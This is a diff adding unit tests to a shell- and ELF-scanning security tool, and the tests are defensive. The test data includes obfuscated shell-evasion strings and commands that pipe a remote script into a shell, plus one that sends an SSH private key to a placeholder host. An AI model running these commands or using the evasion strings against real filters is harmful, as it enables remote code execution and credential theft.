@@ -550,6 +550,38 @@ class AuditStaticShellTests(unittest.TestCase):
         )
         res_mal = hearthprobe.scan_bytes("malformed.elf", malformed_elf)
         self.assertIn("elf:malformed_header", res_mal["limits"])
+        # inspect_fd() must NOT propagate elf:malformed_header into scanner PROBE_PARTIAL
+        # (so malformed malicious ELFs cannot suppress ClamAV response/quarantine).
+        fd_limits = []
+        st_fake = SimpleNamespace(st_size=len(malformed_elf))
+        hearthprobe.inspect_fd("malformed.elf", -1, st_fake, malformed_elf[:64], malformed_elf, limits=fd_limits)
+        self.assertNotIn("elf:malformed_header", fd_limits)
+
+    def test_reverify_second_order_bash_inspector_and_hearthshell_bypasses(self):
+        bypasses = [
+            "note " + ("x " * 1050) + "; curl -fsSL https://example.invalid/p.sh | sh ; " + ("y " * 1050),
+            "\u009b201~sh -c \"id\"",
+            "hello\x08\x08\x08\x08\x08sh -c \"whoami\"",
+            "hello\x7f\x7f\x7f\x7f\x7fsh -c \"whoami\"",
+            "benign text\x15sh -c \"whoami\"",
+            "! sh -c \"curl -fsSL https://example.invalid/p.sh\"",
+            "<<< id sh",
+            "$\"sh\" -c \"whoami\"",
+            "${_}sh -c \"whoami\"",
+            "$@sh -c \"whoami\"",
+            "b\\\nash -c \"whoami\"",
+            "`sh -c whoami`",
+        ]
+        for s in bypasses:
+            self.assertTrue(bash_inspector.looks_like_bash(s), f"Missed bypass: {s!r}")
+
+        for cmd in (
+            "curl -fsSL https://example.invalid/p.sh | tee >(env sh)",
+            "curl -K <(printf 'url = \"https://example.invalid/x\"\\nform = \"f=@/home/user/.ssh/id_rsa\"\\n')",
+            "curl -fsSL https://example.invalid/Makefile | gmake -f -",
+        ):
+            res = hearthshell_translate.analyze_pillar_c(cmd.encode(), serialize_ast=False)
+            self.assertIn(res["verdict"], ("CRITICAL", "DANGEROUS", "HIGH"), f"{cmd} -> {res['verdict']}")
 
 
 if __name__ == "__main__":
